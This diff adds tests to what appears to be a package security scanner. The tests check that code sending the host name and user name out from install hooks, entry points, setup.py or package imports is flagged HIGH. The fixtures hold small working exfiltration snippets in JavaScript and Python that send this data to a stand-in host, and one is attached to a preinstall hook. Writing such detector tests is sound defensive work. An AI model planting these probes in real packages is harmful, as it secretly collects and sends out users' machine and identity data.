@@ -822,3 +822,42 @@ def test_secrets_sent_when_a_python_package_is_imported_is_high(tmp_path):
     })
     report = scan([root], package=True)
     assert "BS-EX-001" in {f.rule.id for f in report.findings if f.level is Level.HIGH}
+
+
+# Who and where it runs, read and sent ----------------------------------------------------
+
+PROBE_JS = (
+    "const os = require('os');\nconst https = require('https');\n"
+    "const data = JSON.stringify({ h: os.hostname(), u: os.userInfo().username });\n"
+    "const req = https.request({ hostname: 'example.invalid', method: 'POST' });\n"
+    "req.write(data);\nreq.end();\n")
+PROBE_PY = ("import getpass, socket, urllib.request\n"
+            "urllib.request.urlopen('https://example.invalid/?h=' + socket.gethostname()"
+            " + '&u=' + getpass.getuser())\n")
+
+
+def test_code_that_reads_who_and_where_it_runs_and_sends_it_is_high(tmp_path):
+    cases = {
+        "hook": {"package.json": package({"preinstall": "node probe.js"}), "probe.js": PROBE_JS},
+        "main": {"package.json": json.dumps({"name": "demo", "main": "probe.js"}),
+                 "probe.js": PROBE_JS},
+        "setup": {"setup.py": PROBE_PY},
+        "import": {"setup.py": "from setuptools import setup\nsetup()\n",
+                   "demo/__init__.py": PROBE_PY},
+    }
+    for name, files in cases.items():
+        report = scan([build(tmp_path / name, files)], package=True)
+        found = {(f.rule.id, f.level) for f in report.findings}
+        assert ("BS-RC-001", Level.HIGH) in found, name
+        assert ("BS-RC-002", Level.INFO) in found, name
+
+
+def test_reading_who_and_where_without_sending_it_stays_info(tmp_path):
+    root = build(tmp_path, {
+        "package.json": json.dumps({"name": "demo", "main": "index.js"}),
+        "index.js": ("const os = require('os');\nconst host = os.hostname();\n"
+                     "module.exports = (m) => require('https').get('x' + host + m);\n"),
+    })
+    report = scan([root], package=True)
+    assert {f.rule.id for f in report.findings} == {"BS-RC-002"}
+    assert {f.level for f in report.findings} == {Level.INFO}
